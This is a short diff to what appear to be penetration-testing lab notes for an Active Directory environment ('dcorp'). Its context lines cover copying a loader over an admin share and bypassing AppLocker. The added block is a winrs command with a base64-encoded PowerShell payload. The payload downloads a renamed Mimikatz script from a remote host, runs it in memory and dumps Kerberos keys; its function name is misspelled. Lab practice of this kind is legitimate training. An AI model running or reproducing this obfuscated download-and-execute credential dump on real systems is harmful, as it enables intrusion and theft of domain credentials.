@@ -24,3 +24,8 @@ echo F | xcopy C:\Users\Public\Loader.exe \\dcorp-mgmt\C$\Users\Public\Loader.ex
 **• Escalate privilege to DA by abusing derivative local admin through dcorp-adminsrv.On dcorp-adminsrv, tackle application allowlisting using:** 
 	**– Gaps in Applocker rules.** 
 	**– Disable Applocker by modifying GPO applicable to dcorp-adminsrv**
+
+
+```
+winrs -r:dcorp-mgmt "powershell -EncodedCommand aQBlAHgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABTAHkAcwB0AGUAbQAuAE4ARQBUAC4AVwBlAGIAQwBsAGkAZQBuAHQAKQAuAEQAbwB3AG4AbABvAGEAZABTAHQAcgBpAG4AZwAoACcAaAB0AHQAcAA6AC8ALwAxADcAMgAuADEANgAuADEAMAAwAC4ANgA4AC8ASQBuAHYAbwBrAGUALQBUAGgAZQBLAGEAdAB6AC4AcABzADEAJwApADsAIABJAG4AdgBvAGsAZQAtAFQAaABlAEsAYQB0ACAALQBDAG8AbQBtAGEAbgBkACAAJwBzAGUAawB1AHIAbABzAGEAOgA6AGUAawBlAHkAcwAnAA=="
+```
